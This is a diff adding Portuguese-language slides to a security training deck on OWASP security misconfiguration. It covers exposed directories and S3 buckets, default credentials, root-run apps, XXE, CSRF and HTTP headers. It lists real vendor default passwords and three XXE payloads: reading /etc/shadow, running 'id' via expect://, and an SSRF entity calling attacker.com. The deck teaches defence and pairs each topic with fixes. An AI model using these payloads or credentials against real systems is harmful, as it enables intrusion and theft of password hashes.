@@ -13,6 +13,75 @@
 Lista de credenciais padrão usada no material: github.com/ihebski/DefaultCreds-cheat-sheet. Pergunte: quem já subiu um container com USER root no Dockerfile?
 -->
 
+
+---
+
+<div class="eyebrow">A02 · NA PRÁTICA</div>
+
+# Pastas e buckets abertos
+
+<div class="grid grid-cols-2 gap-6 mt-6 items-start">
+<div class="flex flex-col gap-3">
+  <img src="/img/a02-google-index-of.webp" alt="Busca no Google por index of" class="fig h-28" />
+  <img src="/img/a02-index-of.webp" alt="Página Index of listando pastas de um site" class="fig h-28" />
+  <div class="cap">Buscar <code>"index of"</code> no Google já encontra sites com listagem de diretórios ligada.</div>
+</div>
+<div>
+  <img src="/img/a02-s3.webp" alt="Atacante encontra bucket S3 mal configurado e baixa os arquivos" class="fig h-52" />
+  <div class="cap">Bucket S3 aberto: o atacante encontra o nome, lista e baixa os arquivos com a própria CLI da AWS.</div>
+</div>
+</div>
+
+---
+
+<div class="eyebrow">A02 · USUÁRIO E SENHA PADRÃO</div>
+
+# A senha que vem de fábrica
+
+<div class="grid grid-cols-2 gap-8 mt-4 items-start">
+<div>
+  <img src="/img/a02-shodan.webp" alt="Resultado do Shodan com servidores expostos" class="fig h-64" />
+  <div class="cap">O Shodan indexa serviços expostos na internet. Achar um painel de admin é questão de minutos.</div>
+</div>
+<div class="text-sm">
+
+| App | Usuário | Senha |
+|---|---|---|
+| Apache Tomcat | admin | admin |
+| Apache Tomcat | admin | j5Brn9 |
+| GitLab | root | 5iveL!fe |
+| MSSQL | sa | *(vazia)* |
+| MSSQL | sa | Password123 |
+| MySQL | root | *(vazia)* |
+| SonarQube | admin | admin |
+| SonicWALL | admin | password |
+
+<div class="cap">Fonte: github.com/ihebski/DefaultCreds-cheat-sheet</div>
+
+</div>
+</div>
+
+---
+
+<div class="eyebrow">A02 · PRIVILÉGIOS</div>
+
+# E se a aplicação roda como root?
+
+<div class="grid grid-cols-2 gap-8 mt-6 items-center">
+<div>
+  <img src="/img/a02-passwd-shadow.webp" alt="Conteúdo de /etc/passwd e /etc/shadow" class="fig h-72" />
+</div>
+<div>
+
+Uma aplicação rodando como **root** pode fazer qualquer operação no sistema.
+
+Basta uma falha de leitura de arquivo (XXE, path traversal…) para o atacante ler o `/etc/shadow`, que guarda os hashes de senha e só o root pode abrir.
+
+**Correção:** crie um usuário sem privilégios para a aplicação. No Docker, use `USER app` no Dockerfile.
+
+</div>
+</div>
+
 ---
 layout: two-cols-header
 ---
@@ -104,6 +173,67 @@ Document doc = f.newDocumentBuilder()
 
 </div>
 
+
+---
+
+<div class="eyebrow">A02 · XXE</div>
+
+# Uma entidade, três ataques
+
+<div class="grid grid-cols-3 gap-4 mt-6">
+<div>
+
+**Leitura de arquivo**
+
+```xml
+<!DOCTYPE p [
+  <!ENTITY tipo SYSTEM
+    "file:///etc/shadow">
+]>
+<produto>
+  <tipo>&tipo;</tipo>
+</produto>
+```
+
+</div>
+<div>
+
+**Execução de comando**
+
+```xml
+<!DOCTYPE p [
+  <!ENTITY tipo SYSTEM
+    "expect://id">
+]>
+<produto>
+  <tipo>&tipo;</tipo>
+</produto>
+```
+
+</div>
+<div>
+
+**Requisição (SSRF)**
+
+```xml
+<!DOCTYPE p [
+  <!ENTITY tipo SYSTEM
+    "http://attacker.com/x">
+]>
+<produto>
+  <tipo>&tipo;</tipo>
+</produto>
+```
+
+</div>
+</div>
+
+<div class="tip">
+
+A execução de comandos depende do ambiente (o exemplo usa o wrapper `expect://` do PHP). Leitura de arquivo e SSRF funcionam em qualquer parser que processe DTD, inclusive no Java.
+
+</div>
+
 ---
 
 <div class="eyebrow">A02 · CROSS-SITE REQUEST FORGERY (CSRF)</div>
@@ -137,6 +267,24 @@ http.csrf(Customizer.withDefaults());
 
 </div>
 
+
+---
+
+<div class="eyebrow">A02 · CSRF EM DIAGRAMAS</div>
+
+# O ataque e a defesa
+
+<div class="grid grid-cols-2 gap-8 mt-6 items-start">
+<div>
+  <img src="/img/a02-csrf.webp" alt="Fluxo do ataque CSRF via link de phishing" class="fig h-64" />
+  <div class="cap"><b>Ataque:</b> link de phishing dispara a ação no site em que a vítima já está logada.</div>
+</div>
+<div>
+  <img src="/img/a02-csrf-token.webp" alt="Servidor rejeita POST sem token CSRF" class="fig h-64" />
+  <div class="cap"><b>Defesa:</b> sem o token CSRF, o servidor rejeita o POST.</div>
+</div>
+</div>
+
 ---
 
 <div class="eyebrow">A02 · CABEÇALHOS HTTP</div>
@@ -163,3 +311,37 @@ http.headers(h -> h
 <!--
 HSTS preload: hstspreload.org permite que o domínio já venha "só HTTPS" embutido no navegador. Mostre os cabeçalhos de um site real no DevTools, aba Network.
 -->
+
+---
+
+<div class="eyebrow">A02 · CABEÇALHOS EM DIAGRAMAS</div>
+
+# CORS e HSTS
+
+<div class="grid grid-cols-2 gap-8 mt-6 items-start">
+<div>
+  <img src="/img/a02-cors.webp" alt="Navegador bloqueia resposta de outra origem" class="fig h-60" />
+  <div class="cap"><b>CORS:</b> o navegador bloqueia a resposta se o servidor não autorizar a origem do script.</div>
+</div>
+<div>
+  <img src="/img/a02-hsts.webp" alt="Fluxo HTTP com redirecionamento e HSTS" class="fig h-60" />
+  <div class="cap"><b>HSTS:</b> depois da primeira visita, o navegador nem tenta mais HTTP. Lista de preload: hstspreload.org</div>
+</div>
+</div>
+
+---
+
+<div class="eyebrow">A02 · CABEÇALHOS EM DIAGRAMAS</div>
+
+# X-Frame-Options e CSP
+
+<div class="grid grid-cols-2 gap-8 mt-6 items-start">
+<div>
+  <img src="/img/a02-x-frame-options.webp" alt="Comportamento de DENY e SAMEORIGIN em iframes" class="fig h-60" />
+  <div class="cap"><b>X-Frame-Options:</b> <code>DENY</code> bloqueia qualquer iframe; <code>SAMEORIGIN</code> só libera para o mesmo site.</div>
+</div>
+<div>
+  <img src="/img/a02-csp.webp" alt="Navegador só carrega recursos permitidos pela CSP" class="fig h-60" />
+  <div class="cap"><b>CSP:</b> o navegador só carrega scripts e recursos das origens listadas na política.</div>
+</div>
+</div>
